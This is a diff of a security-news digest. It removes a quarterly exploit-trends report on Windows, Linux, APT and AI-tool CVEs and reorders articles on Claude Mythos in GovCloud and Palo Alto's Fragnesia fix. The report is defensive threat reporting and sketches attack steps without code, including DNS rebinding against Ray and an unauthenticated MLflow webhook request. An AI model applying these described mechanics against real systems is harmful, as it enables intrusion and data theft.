-CVE-2017-0199: a vulnerability in Microsoft Office and WordPad that allows an attacker to gain control over the system.
-
-CVE-2023-38831: a vulnerability in WinRAR that involves improper handling of objects within an archive.
-
-CVE-2025-6218: another WinRAR vulnerability that allows specifying a relative path to extract files into an arbitrary directory, potentially leading to malicious command execution.
-
-CVE-2025-8088: a vulnerability exploited in much the same way as CVE-2025-6218. To bypass the check on the extraction directory, attackers abuse NTFS alternate data streams.
-
-The sheer frequency with which these vulnerabilities are exploited underscores the need to install security fixes promptly on vulnerable systems.
-
-In Q3 2026, the number of Windows users who encountered exploits grew by about 24 p. p. compared with the previous reporting period. After a prolonged decline, this metric returned to the 2025 average.
-
-Dynamics of the number of Windows users encountering exploits, Q1 2025 — Q3 2026. The number of users who encountered exploits in Q1 2025 is taken as 100% (download)
-
-The number of registered vulnerabilities in the Linux operating system also grew steadily. With the advent of AI technologies, some labs started finding vulnerabilities in large numbers. In Q3 2026, researchers began disclosing information about them, often together with working exploits. However, we have not observed mass exploitation of these vulnerabilities, as such exploits typically target specific Linux kernel versions and distributions. This is largely because most of these exploits are also AI-generated. Below are some of the named vulnerabilities published in Q3 2026:
-
-CVE-2026-64600 (RefluXFS): a vulnerability in XFS copy-on-write. Exploiting it gives an attacker read and write access in the kernel, with the same impact as vulnerabilities in the Dirty Frag family.
-
-CVE-2026-64531 (OVSwrap): a vulnerability in the Open vSwitch module, which is used for virtualization, containerization, and cloud infrastructure. Under certain conditions, nested operations in the kernel module can cause memory corruption, leading to privilege escalation.
-
-CVE-2026-64561 (Zapscape): a vulnerability from a series of isolation-bypass issues (ITScape, Januscape) that allow an attacker to escape a KVM virtual machine. The issue was found in the shadow memory management unit (shadow MMU) implementation in KVM/x86.
-
-CVE-2026-64564 (SCTPhantom): a use-after-free vulnerability that arises in the SCTP subsystem. The vulnerable code mishandles the address configuration the protocol uses.
-
-CVE-2026-43502 (ZcopyReaper): another issue related to zero-copy operations when copying data to a buffer and to the synchronization of actions on a shared buffer. The vulnerability can be exploited to read and overwrite immutable data in the kernel.
-
-At the moment, the vulnerabilities described above are of only theoretical interest, because in most cases they target a specific kernel version and distribution. They may become popular with attackers over time if it turns out they can be ported.
-
-The list of the most frequently exploited Linux vulnerabilities has not changed. It still consists of well-known, relatively old issues:
-
-CVE-2022-0847: a vulnerability known as Dirty Pipe, which enables privilege escalation and the hijacking of running applications.
-
-CVE-2019-13272: a vulnerability caused by improper handling of privilege inheritance, which can be exploited to achieve privilege escalation.
-
-CVE-2021-22555: a heap overflow vulnerability in the Netfilter kernel subsystem.
-
-CVE-2023-32233: another vulnerability in the Netfilter subsystem that allows an attacker to trigger a use-after-free condition and escalate privileges through improper handling of network requests.
-
-Dynamics of the number of Linux users encountering exploits, Q1 2025 — Q3 2026. The number of users who encountered exploits in Q1 2025 is taken as 100% (download)
-
-In Q3 2026, we observed a further increase in the number of Linux users who encountered exploits. Given the upward trend in the total number of vulnerabilities for this operating system described above, users will encounter exploits increasingly often. The problem of delayed patching is getting worse, as the maintainers of some distributions have stated.
-
-It is worth noting that a growing number of supposedly working exploits have recently been generated with AI. This happens especially often when published critical vulnerabilities are widely covered in the media, attracting the community’s attention. These “exploits” are hard to tell apart from real ones. Checking them also takes researchers’ time and resources, which ultimately complicates vulnerability validation and the release of security patches.
-
-Most common published exploits
-
-In Q3 2026, Exchange and browser exploits reappeared in the breakdown of published exploits by software type. As in the previous reporting period, no exploits for Microsoft Office were published. However, the share of SharePoint, which returned to our statistics in the second quarter, nearly doubled.
-
-Distribution of published exploits by platform, Q1 2026 (download)
-
-Distribution of published exploits by platform, Q2 2026 (download)
-
-Distribution of published exploits by platform, Q3 2026 (download)
-
-Vulnerability exploitation in APT attacks
-
-We analyzed which vulnerabilities were exploited in APT attacks during Q3 2026. The ranking below draws on our telemetry, our research, and open sources.
-
-TOP 10 vulnerabilities exploited in APT attacks, Q3 2026 (download)
-
-APT groups continue to exploit recently published vulnerabilities. For example, CVE-2026-0257 was published in May this year and CVE-2026-15409 in July, and both were seen in real-world attacks almost immediately after publication. However, all of these security issues affect the same types of software: remote access and infrastructure management systems once again appeared in the TOP 10. The widespread integration of AI agents has left its mark on the ranking of the most frequently exploited vulnerabilities: a vulnerability in Langflow made the list again.
-
-C2 frameworks
-
-In this section, we examine the most popular C2 frameworks used by APT groups and analyze the vulnerabilities targeted by the exploits that interacted with C2 agents in APT attacks.
-
-The chart below shows the frequency of known cases of C2 framework use in attacks in Q3 2026, according to open sources.
-
-TOP 10 C2 frameworks used by APTs to compromise user systems, Q3 2026 (download)
-
-Compared to Q2, threat actors used Cobalt Strike more often, and it now ranks first. The most common frameworks of the previous quarter – Metasploit, AdaptixC2, Havoc, and Sliver – remain popular with APT groups. The remaining tools were either seen only in isolated attacks, or relied on custom agents that are hard to attribute to any particular framework. Below are the vulnerabilities that were exploited as part of, or together with, the most common C2 frameworks.
-
-CVE-2021-4034 (also known as PwnKit): a vulnerability in the pkexec utility used for local privilege escalation.
-
-CVE-2021-3156: the Baron Samedit vulnerability, a memory corruption and buffer overflow issue in the sudo utility. Exploiting this vulnerability allows an attacker to run commands with elevated privileges.
-
-CVE-2023-46747: a critical vulnerability in the Configuration utility for traffic management (Traffic Management User Interface, TMUI). It allows an unauthenticated user to run commands on the management server as root.
-
-CVE-2025-25257: an SQL injection vulnerability in FortiWeb Fabric Connector that allows code execution on the target system. Because the vulnerable software controls access to the infrastructure, the impact of exploitation is hard to overstate.
-
-CVE-2026-43284: an already familiar vulnerability from the Dirty Frag family, which affected the Linux caching subsystem. An attacker can exploit this vulnerability to escalate privileges on the system.
-
-The popularity of these vulnerabilities suggests that threat actors have a stock of publicly available exploits, and that some systems remain unpatched. Note that this may stem from how these systems operate.
-
-LLM/AI tool vulnerabilities
-
-This section analyzes data published in the Kaspersky vulnerability knowledge base. We reviewed the Q3 2026 version of the database.
-
-In the previous report, we looked at examples of vulnerable software that used AI as part of its algorithm or as its core functionality. Let us see how the trend in registered vulnerabilities in AI tools changed over the past quarter.
-
-Number of published vulnerabilities in LLMs, AI tools, and plugins with similar functionality, 2025–2026 (download)
-
-In Q3, the registration of vulnerabilities in AI tools slowed slightly. However, the total number of registered issues is still several times higher than last year and remains quite high. Let us also look at the main vulnerabilities of Q3 by CWE type:
-
-CWE-306
-
-Missing Authentication for Critical Function
-
-24
-
-CWE-94
-
-Code Injection
-
-23
-
-CWE-78
-
-OS Command Injection
-
-9
-
-CWE-862
-
-Missing Authorization
-
-9
-
-CWE-639
-
-Authorization Bypass Through User-Controlled Key
-
-7
-
-CWE-22
-
-Path Traversal
-
-6
-
-TOP 6 vulnerability types in products that implement or use AI/LLM logic, 2026
-
-The list shows that the main weak points of AI tooling are the components that process and pass on LLM output: connectors, interfaces, command lines, and file systems. They account for most of the vulnerabilities that affect the security of the tools themselves. The main problem with AI-powered software is missing or improperly implemented authentication.
-
-Notable vulnerabilities
-
-As mentioned above, the number of vulnerabilities grows as AI tooling evolves. However, the vulnerabilities that have appeared recently are mostly similar to each other, so we are presenting the ones that we find most interesting from an exploitation perspective.
-
-CVE-2025-62593: a vulnerability in Ray (Ray-Project)
-
-This vulnerability was registered in November 2025, but according to the KEV catalog, it was not until the third quarter of 2026 that it was exploited in real-world attacks.
-
-Ray is a computing platform used to scale applications. It redistributes the resources of a computing cluster to speed them up. Ray has a dedicated monitoring dashboard for tracking task status and facilitating deployments. Commands and tasks are launched from this dashboard through the system API. The only API protections are the Same-Origin Policy and a check of the request’s User-Agent header. As a result, an attacker can perform a DNS rebinding attack to make the API accept malicious requests and bypass these restrictions. Exploitation of this vulnerability works as follows.
-
-The user’s browser opens a site controlled by the attacker. JavaScript code runs and loads a DNS A record with the original IP address. The TTL of the server responses is so short that the browser keeps sending repeated requests, but the responses now contain the localhost address. As a result, the application handles local requests instead of requests from an external source, and these requests run without authentication. Since Ray’s protections check only the request headers rather than the whole request, an application connected to Ray through the API can run arbitrary commands without restriction.
-
-CVE-2026-49869: a vulnerability in Kestra OSS
-
-A vulnerability in the Kestra orchestrator allows an unauthenticated user to craft an API request that passes validation even if the address is only a partial match. As a result, attackers can execute code remotely with root privileges and gain virtually unrestricted access to system functions.
-
-CVE-2026-55255: a vulnerability in Langflow
-
-This is another vulnerability in a tool for building and deploying AI agents, caused by incorrect handling of user access. It is an Insecure Direct Object Reference (IDOR) vulnerability that allows an attacker to run commands in the system as another user, with that user’s privilege level. The only limitation on exploiting it is that the attacker must be authenticated.
-
-CVE-2026-64849: a vulnerability in MLflow
-
-The vulnerability can be exploited with a single unauthenticated POST request to /api/2.0/mlflow/webhooks/{id}/test, which allows an attacker to obtain data from cloud environments and the system environment. This can serve as a starting point for gaining access to an organization’s internal systems and for controlling assets on cloud platforms.
-
-CVE-2026-43503: the DirtyClone vulnerability
-
-This is another vulnerability in the Linux caching subsystem, and it belongs to the Dirty Frag family. The kernel handles a flag incorrectly, which makes it possible to perform write operations to the page cache. An attacker can create a local connection and send specially crafted packets to perform a controlled write of data to critical operating system files.
-
-Intended and vulnerable code execution flows
-
-Conclusion and advice
-
-In Q3, AI tools continued to have a significant impact on vulnerability discovery. With these tools, attackers adapt faster and can work vulnerabilities into their attack chains as soon as they are published. Not all LLM-generated exploits actually work. Still, the total number of identified security issues is many times higher than in previous years, so the workload for system administrators and security professionals is growing. The rapid spread of information about new critical vulnerabilities raises the bar for protecting corporate infrastructure. If a patch cannot be installed promptly, organizations need to understand how a potentially vulnerable AI component could lead to a system compromise. They should then take timely mitigating measures, such as restricting the service’s access to installed applications or blocking its internet access.
-
-Prioritizing security fixes becomes critical: to mitigate risks, organizations should consider the likelihood that vulnerabilities will be exploited and how the software is actually used in their environment. You can use our Kaspersky Vulnerability Management solution for this. It helps prioritize patches and automate installation, and it provides a single vulnerability management cycle across the corporate environment. In addition, endpoint protection remains a key component of organizational security. This includes both preventive measures, such as monitoring the overall state of systems, and reactive measures that enable an effective response to emerging threats. Kaspersky Next is one of the Kaspersky products that handle these tasks.
-
 ### [ZDI-26-1167: Apache Pinot ingestFromURI Exposed Dangerous Method Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1167/)
 2026-12-01 · ZDI Published Advisories
 Evidence: first-party · single source · full text
@@ -41627,52 +42001,6 @@ November 25, 2026: Rapid7 requests clarity on whether CVE-2026-129271 (Published
 
 November 30, 2026: This disclosure.
 
-### [Verified U.S. public sector cyber defenders can now find and fix hidden vulnerabilities with Claude Mythos in AWS GovCloud](https://claude.com/resources/articles/claude-mythos-5-2-in-aws-govcloud)
-2026-11-30 · Claude Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US)
-
-Verified U.S. public sector security teams can now use Claude Mythos 5.2, Opus 5.5, and Sonnet 5.5 for cyber defense through Amazon Bedrock in AWS GovCloud (US).
-
-This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US). It’s also the first region where approved customers can use Mythos with workloads subject to ITAR.
-
-Account owners and admins can apply to give their security teams access through Anthropic’s Cyber Verification Program.
-
-Finding hidden vulnerabilities beneath the surface
-
-Agencies must protect the services they provide from being disrupted by cyber attacks. This includes critical services that support benefit payments, emergency response, and public health.
-
-When code is checked one service at a time, serious vulnerabilities can remain hidden. This includes vulnerabilities stemming from how systems connect and work together. Several weaknesses that look minor on their own can be linked into an exploit chain that allows attackers to access sensitive information, gain control of systems, or disrupt key services.
-
-Claude helps teams know where they are vulnerable and what to fix first. Mythos 5.2 catches more vulnerabilities than our previous models, and is better at reproducing and fixing them.
-
-“Government security teams have told us they want frontier AI for cyber defense without giving up the controls their missions require. With Claude Mythos 5.2 in AWS GovCloud (US), verified defenders can find and fix vulnerabilities faster, on infrastructure built for ITAR workloads and operated by U.S. citizens,” said Alex Martinez, Director of Global Government Solutions Architecture at AWS.
-
-What cyber defenders have found with Mythos models
-
-A subset of organizations in our earlier limited-access program reported they uncovered at least 129,000 verified software vulnerabilities between April and July 2026.
-
-Booz Allen took part in the program. Using Claude Mythos Preview, one analyst reviewed eight production systems across 138 repositories in twelve days. Booz Allen says a review at that scale would otherwise have taken several months with a larger team.
-
-“To ensure U.S. advantage against adversaries, it’s critical that the government can use cyber models to proactively harden against rapidly evolving threats,” said Brad Medairy, president of national cybersecurity at Booz Allen. “Our research shows that vulnerability discovery remains a clear U.S. advantage over other global models — an important differentiator to maintain.”
-
-Increasing validation and remediation capacity
-
-Mythos can find vulnerabilities and draft fixes, but it takes people who know their systems to verify those findings, decide what matters most, and approve each fix.
-
-As the volume of findings grows, so does that work. Validation is the new bottleneck. IT leaders should plan to increase validation and remediation capacity as they speed up discovery.
-
-Cyber Verification Program now available in AWS GovCloud (US)
-
-To keep advanced capabilities in the hands of defenders, access to Mythos 5.2 in AWS GovCloud (US) is limited to verified organizations through the Cyber Verification Program (“CVP”) and additional eligibility requirements. Not every applicant will qualify.
-
-CVP also covers Claude Opus 5.5 and Sonnet 5.5. These models are already generally available in AWS GovCloud (US), and CVP verification adjusts their cyber safeguards so defenders can do more security work.
-
-Claude Mythos 5.2 is available to verified organizations through Amazon Bedrock in AWS GovCloud (US).
-
-Learn more about Anthropic’s solutions for government or read the AWS announcement.
-
 ### [Finding and fixing an 18-year-old vulnerability in server firmware](https://www.anthropic.com/research/server-firmware-vulnerability)
 2026-11-30 · Anthropic Frontier Red Team
 Evidence: first-party · single source · full text
@@ -41737,6 +42065,52 @@ The vulnerability is now fixed in the EDK II reference code on GitHub, and we ha
 
 That time frame is not unique to this flaw. Traditional vulnerability response processes for system firmware are struggling to keep pace with AI-powered vulnerability discovery. New approaches to coordination, testing, mitigation, and security updates are needed to address the growing threat of AI-enabled attacks. Anthropic is investing significantly in proactively hardening foundational system firmware, including through disclosures like this one. As industry-wide discussions about improving firmware security response continue, we will keep working with TianoCore, firmware vendors, and Akrites to help fixes reach machines sooner.
 
+### [Verified U.S. public sector cyber defenders can now find and fix hidden vulnerabilities with Claude Mythos in AWS GovCloud](https://claude.com/resources/articles/claude-mythos-5-2-in-aws-govcloud)
+2026-11-30 · Claude Blog · Microsoft Security
+Evidence: first-party · single source · full text
+
+> This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US)
+
+Verified U.S. public sector security teams can now use Claude Mythos 5.2, Opus 5.5, and Sonnet 5.5 for cyber defense through Amazon Bedrock in AWS GovCloud (US).
+
+This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US). It’s also the first region where approved customers can use Mythos with workloads subject to ITAR.
+
+Account owners and admins can apply to give their security teams access through Anthropic’s Cyber Verification Program.
+
+Finding hidden vulnerabilities beneath the surface
+
+Agencies must protect the services they provide from being disrupted by cyber attacks. This includes critical services that support benefit payments, emergency response, and public health.
+
+When code is checked one service at a time, serious vulnerabilities can remain hidden. This includes vulnerabilities stemming from how systems connect and work together. Several weaknesses that look minor on their own can be linked into an exploit chain that allows attackers to access sensitive information, gain control of systems, or disrupt key services.
+
+Claude helps teams know where they are vulnerable and what to fix first. Mythos 5.2 catches more vulnerabilities than our previous models, and is better at reproducing and fixing them.
+
+“Government security teams have told us they want frontier AI for cyber defense without giving up the controls their missions require. With Claude Mythos 5.2 in AWS GovCloud (US), verified defenders can find and fix vulnerabilities faster, on infrastructure built for ITAR workloads and operated by U.S. citizens,” said Alex Martinez, Director of Global Government Solutions Architecture at AWS.
+
+What cyber defenders have found with Mythos models
+
+A subset of organizations in our earlier limited-access program reported they uncovered at least 129,000 verified software vulnerabilities between April and July 2026.
+
+Booz Allen took part in the program. Using Claude Mythos Preview, one analyst reviewed eight production systems across 138 repositories in twelve days. Booz Allen says a review at that scale would otherwise have taken several months with a larger team.
+
+“To ensure U.S. advantage against adversaries, it’s critical that the government can use cyber models to proactively harden against rapidly evolving threats,” said Brad Medairy, president of national cybersecurity at Booz Allen. “Our research shows that vulnerability discovery remains a clear U.S. advantage over other global models — an important differentiator to maintain.”
+
+Increasing validation and remediation capacity
+
+Mythos can find vulnerabilities and draft fixes, but it takes people who know their systems to verify those findings, decide what matters most, and approve each fix.
+
+As the volume of findings grows, so does that work. Validation is the new bottleneck. IT leaders should plan to increase validation and remediation capacity as they speed up discovery.
+
+Cyber Verification Program now available in AWS GovCloud (US)
+
+To keep advanced capabilities in the hands of defenders, access to Mythos 5.2 in AWS GovCloud (US) is limited to verified organizations through the Cyber Verification Program (“CVP”) and additional eligibility requirements. Not every applicant will qualify.
+
+CVP also covers Claude Opus 5.5 and Sonnet 5.5. These models are already generally available in AWS GovCloud (US), and CVP verification adjusts their cyber safeguards so defenders can do more security work.
+
+Claude Mythos 5.2 is available to verified organizations through Amazon Bedrock in AWS GovCloud (US).
+
+Learn more about Anthropic’s solutions for government or read the AWS announcement.
+
 ### [CISA Issues Alert After Danfoss Reveals Critical Flaw in Fridge Controllers](https://www.infosecurity-magazine.com/news/cisa-alert-danfoss-critical-flaw/)
 2026-11-26 · Infosecurity Magazine
 Evidence: press · 2 sources · full text
@@ -41778,6 +42152,40 @@ The second wave came on November 1-2 and used the same playbook, although this t
 In both campaigns, affected controllers included older Danfoss models that no longer received security updates (AK-SM800 and AK-SC355) and/or newer models running outdated firmware (AK-SM800A).
 
 Retailers in the UK were largely unaffected as Danfoss is a less popular brand in the country. A major industry effort was launched to ensure that legacy flaws from a manufacturer called RDM were patched to improve cyber resilience in the sector, according to Pen Test Partners.
+
+### [Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks](https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/)
+2026-11-25 · Infosecurity Magazine
+Evidence: press · 37 sources · full text
+
+> Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October
+
+Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
+
+The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
+
+Palo Alto rated the advisory informational and did not assign a CVSS score.
+
+Exploited Through PHP2Shell
+
+Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
+
+That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
+
+Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
+
+Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
+
+Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
+
+Who Needs to Patch Now
+
+Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
+
+Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
+
+The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
+
+That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service.
 
 ### [Microsoft Perception (formerly Project Perception): When Exploits Move at Machine Speed](https://www.levelblue.com/blogs/levelblue-blog/microsoft-project-perception-when-exploits-move-at-machine-speed)
 2026-11-25 · LevelBlue Blog · LevelBlue
@@ -41968,40 +42376,6 @@ References
 11. LevelBlue, "LevelBlue Services for Microsoft Security", accessed 5 November 2026.
 
 12. Microsoft Security Blog, "Security for the agentic era, powered by Microsoft Perception", 17 November 2026. 13. Microsoft, "Microsoft Ignite 2026 Book of News", 17 November 2026.
-
-### [Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks](https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/)
-2026-11-25 · Infosecurity Magazine
-Evidence: press · 37 sources · full text
-
-> Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October
-
-Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
-
-The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
-
-Palo Alto rated the advisory informational and did not assign a CVSS score.
-
-Exploited Through PHP2Shell
-
-Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
-
-That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
-
-Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
-
-Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
-
-Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
-
-Who Needs to Patch Now
-
-Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
-
-Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
-
-The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
-
-That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service.
 
 ### [Three Attacks, Zero Exploits in Microsoft 365](https://www.huntress.com/blog/three-attacks-zero-exploits-microsoft-365)
 2026-11-25 · Huntress Blog · Huntress
